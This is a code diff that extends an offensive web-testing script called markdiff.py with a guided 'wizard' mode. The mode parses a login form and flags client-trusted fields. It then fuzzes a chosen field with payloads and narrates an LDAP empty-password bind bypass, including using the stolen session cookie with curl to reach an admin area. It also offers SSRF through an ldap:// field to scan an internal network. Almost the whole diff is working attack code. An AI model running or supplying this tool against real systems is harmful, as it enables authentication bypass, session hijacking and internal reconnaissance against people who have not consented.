@@ -32,8 +32,8 @@ Examples:
   markdiff.py -u http://T/login -X POST --ssrf \
       --data 'username=a&password=b&ldapuri=ldap://FUZZ:389' -w hosts.txt
 """
-import argparse, concurrent.futures as cf, statistics, sys, time
-from urllib.parse import quote
+import argparse, concurrent.futures as cf, re, statistics, sys, time
+from urllib.parse import quote, urljoin
 
 try:
     import requests
@@ -136,6 +136,7 @@ def run_diff(args, payloads):
     print()
     print(GRN(f"[+] {hits} anomaly(ies) found") if hits else
           DIM("[-] no differences from baseline - server likely re-validates this field"))
+    return hits
 
 # ---- ssrf timing mode -------------------------------------------------------
 def run_ssrf(args, payloads):
@@ -156,13 +157,127 @@ def run_ssrf(args, payloads):
         print(f"  {col(r['payload']):<30}  {r['code']:>3}  {t:5.2f}s  {col(st)}")
     print(DIM("\n[*] OPEN=service there · CLOSED=host up port shut · filtered=no host/dropped"))
 
+# ---- wizard -----------------------------------------------------------------
+# names/values that scream "the server might trust this from the client"
+SUSPICIOUS = ("ldapuri", "uri", "url", "redirect", "next", "return", "callback",
+              "file", "path", "template", "role", "isadmin", "admin", "price",
+              "amount", "total", "cost", "host", "server", "target", "id",
+              "userid", "user_id", "account", "dn", "ldap")
+SCHEME_RE = re.compile(r"^(ldap|ldaps|http|https|file|gopher|dict|ftp)://|^//|:\d+", re.I)
+
+def _attr(s, name):
+    m = (re.search(rf'{name}\s*=\s*"([^"]*)"', s, re.I) or
+         re.search(rf"{name}\s*=\s*'([^']*)'", s, re.I))
+    return m.group(1) if m else ""
+
+def parse_forms(html, base):
+    forms = []
+    for fm in re.finditer(r"<form\b([^>]*)>(.*?)</form>", html, re.I | re.S):
+        otag, body = fm.group(1), fm.group(2)
+        action = _attr(otag, "action")
+        inputs = []
+        for im in re.finditer(r"<(?:input|textarea|select)\b([^>]*)>", body, re.I):
+            it = im.group(1)
+            name = _attr(it, "name")
+            if name:
+                inputs.append((_attr(it, "type") or "text", name, _attr(it, "value")))
+        forms.append(dict(action=urljoin(base, action) if action else base,
+                          method=(_attr(otag, "method") or "GET").upper(), inputs=inputs))
+    return forms
+
+def _ask(prompt, default=""):
+    try:
+        a = input(CYN(f"  {prompt} ") + (DIM(f"[{default}] ") if default else "")).strip()
+    except EOFError:
+        a = ""
+    return a or default
+
+def _flag(name, value):
+    n = name.lower()
+    if any(k == n or k in n for k in SUSPICIOUS): return True
+    if value and SCHEME_RE.search(value):         return True
+    return False
+
+def wizard(args):
+    print(CYN("\n================ markdiff wizard ================"))
+    print(DIM("  I fetch the form, point out fields the server might TRUST from you,\n"
+              "  build the tamper request, run the checks, and explain the results.\n"))
+    url = args.url or _ask("Target form/login URL", "http://TARGET/login")
+    sess = requests.Session()
+    try:
+        html = sess.get(url, timeout=args.timeout, verify=False,
+                        proxies={"http": args.proxy, "https": args.proxy} if args.proxy else None).text
+    except Exception as e:
+        print(RED(f"  [!] couldn't fetch {url}: {e}")); return
+    forms = parse_forms(html, url)
+    if not forms:
+        print(YEL("  [!] no <form> found - drop to manual: use --data with a FUZZ marker.")); return
+
+    # pick the form (prefer one with a password field)
+    form = next((f for f in forms if any(t == "password" for t, _, _ in f["inputs"])), forms[0])
+    print(GRN(f"  [+] form: {form['method']} {form['action']}"))
+    print(DIM("  fields:"))
+    suspicious = []
+    for t, n, v in form["inputs"]:
+        mark = RED("  <-- SUSPICIOUS (server may trust this)") if _flag(n, v) else ""
+        if _flag(n, v): suspicious.append((n, v))
+        vshow = f" = {v}" if v else ""
+        print(f"    - {YEL(n):<22} ({t}){DIM(vshow)}{mark}")
+    if suspicious:
+        print(CYN("\n  [*] Why those matter: they're client-supplied values the server acts on."))
+        for n, v in suspicious:
+            if SCHEME_RE.search(v or ""):
+                print(f"      - {YEL(n)}={v}  -> you can repoint this (SSRF / choose your own backend).")
+            else:
+                print(f"      - {YEL(n)}  -> tamper it and see if the server re-checks (IDOR / privesc / logic).")
+
+    # decide tamper target + fixed fields
+    pw = next((n for t, n, _ in form["inputs"] if t == "password"), None)
+    userf = next((n for t, n, _ in form["inputs"] if n.lower() in ("username", "user", "login", "email")), None)
+    tamper = _ask("Field to TAMPER (put FUZZ here)", pw or (form["inputs"][0][1] if form["inputs"] else "password"))
+    fixedvals = {}
+    for t, n, v in form["inputs"]:
+        if n == tamper: continue
+        if n == userf:
+            fixedvals[n] = _ask(f"a VALID value for '{n}' (needed for empty-bind test)", v or "admin")
+        else:
+            fixedvals[n] = v  # keep hidden/known values (e.g. ldapuri) as-is
+
+    data = "&".join([f"{n}=FUZZ" if n == tamper else f"{n}={fixedvals.get(n,'')}" for t, n, _ in form["inputs"]])
+    print(CYN("\n  [*] Plan:"))
+    print(f"    POST {form['action']}")
+    print(f"    body: {data}")
+    print(DIM("    -> baseline a wrong value, then try 21 trust payloads (empty, *, admin, 0/-1, ...),\n"
+              "       flag any response that differs (new cookie = you're in).\n"))
+    if sys.stdin.isatty(): _ask("press ENTER to run", "")
+
+    args.url, args.method, args.data = form["action"], "POST", data
+    hits = run_diff(args, BUILTIN)
+
+    print(CYN("\n  [*] What it means:"))
+    if hits:
+        print(GRN("    A payload changed the server's response - most importantly a NEW-COOKIE."))
+        print("    An EMPTY password that returns a session = LDAP unauthenticated-bind bypass:")
+        print(DIM("      the server bound a valid user with no password and let you in. Grab that"))
+        print(DIM("      cookie and browse the authed area:  curl -b 'ldapsession=...' URL/admin"))
+    else:
+        print(YEL("    No difference - the server re-validates this field here."))
+        print(DIM("    Next: try a different field, or --ssrf mode to repoint a uri field internally,"))
+        print(DIM("    or feed a real password wordlist with -w."))
+    if any(SCHEME_RE.search(v or "") for _, v in suspicious):
+        print(CYN("\n  [*] Bonus: a uri/scheme field is present -> try SSRF mode to scan the internal net:"))
+        f = next(n for n, v in suspicious if SCHEME_RE.search(v or ""))
+        print(DIM(f"      markdiff.py -u {form['action']} -X POST --ssrf -w hosts.txt \\\n"
+                  f"        --data '...{f}=ldap://FUZZ:389'"))
+
 # ---- cli --------------------------------------------------------------------
 def main():
     p = argparse.ArgumentParser(prog="markdiff",
         description="Web field tamper + response-diff + SSRF-timing checker. "
                     "Put FUZZ where the payload goes.",
         formatter_class=argparse.RawDescriptionHelpFormatter, epilog=__doc__)
-    p.add_argument("-u", "--url", required=True, help="target URL (may contain FUZZ)")
+    p.add_argument("-u", "--url", help="target URL (may contain FUZZ)")
+    p.add_argument("--wizard", action="store_true", help="guided mode: auto-detect the form, explain, run, narrate")
     p.add_argument("-X", "--method", default="POST", help="HTTP method (default POST)")
     p.add_argument("--data", help="body template, put FUZZ at the field to tamper "
                                   "e.g. 'user=admin&password=FUZZ&ldapuri=ldap://x:389'")
@@ -179,6 +294,12 @@ def main():
     p.add_argument("-v", "--show-all", action="store_true", help="print every request, not just anomalies")
     args = p.parse_args()
 
+    if args.wizard:
+        wizard(args)
+        return
+
+    if not args.url:
+        sys.exit("[!] -u/--url is required (or use --wizard)")
     if FUZZ not in (args.url + (args.data or "")):
         sys.exit(f"[!] no {FUZZ} marker found in --url or --data")
 
